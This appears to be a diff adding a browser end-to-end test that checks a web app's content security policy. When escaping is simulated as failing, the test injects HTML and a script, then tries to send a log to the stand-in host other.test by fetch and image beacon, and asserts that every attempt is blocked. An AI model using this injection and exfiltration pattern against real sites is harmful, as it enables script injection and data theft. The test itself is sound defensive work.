@@ -256,6 +256,13 @@ const WANT = {
     const { p, cx } = await open({ sheet: s }); for (const t of ['bal', 'rep', 'act']) await go(p, t); await p.fill('#q', 'onerror'); await p.waitForTimeout(250);
     ok((await text(p, '#actList')).includes(bad), 'code typed into the sheet is shown as text'); await p.locator('#actList [data-r]').first().click(); await p.click('#editRow'); await p.waitForTimeout(100);
     same(await p.evaluate(() => window.hacked === undefined && !document.querySelector('img')), true, 'and never runs');
+    // Suppose the escaping failed one day: the policy still stops the code, and stops the log leaving the device.
+    const r = await cx.newPage(); await r.goto(APP); await idle(r); const seen = ctl.strays.length;
+    same(await r.evaluate(async x => {
+      document.querySelector('#v-act').innerHTML = x; const el = document.createElement('script'); el.textContent = 'window.hacked = 1'; document.body.append(el);
+      const sent = await fetch('https://other.test/take?log=1', { mode: 'no-cors' }).then(() => 'sent', () => 'blocked'); new Image().src = 'https://other.test/take?log=2';
+      await new Promise(f => setTimeout(f, 300)); return [window.hacked === undefined, sent];
+    }, bad), [true, 'blocked'], 'injected code does not run, and nothing can be sent to another site'); same(ctl.strays.length, seen, 'the other site received no request'); await r.close();
     const q = await cx.newPage(); await q.goto('https://other.test/frame.html'); await q.waitForTimeout(500);
     same(await q.frames()[1].evaluate(() => document.body ? document.body.textContent.trim() : ''), '', 'inside another site’s page the app stays blank');
     await q.goto('https://app.test/frame.html'); await q.frames()[1].waitForFunction(() => state.booted && snap && !state.syncing); same(await q.frames()[1].evaluate(() => [document.documentElement.classList.contains('embed'), bal('Account B')]), [true, 3600.41], 'inside a page of its own site it runs');
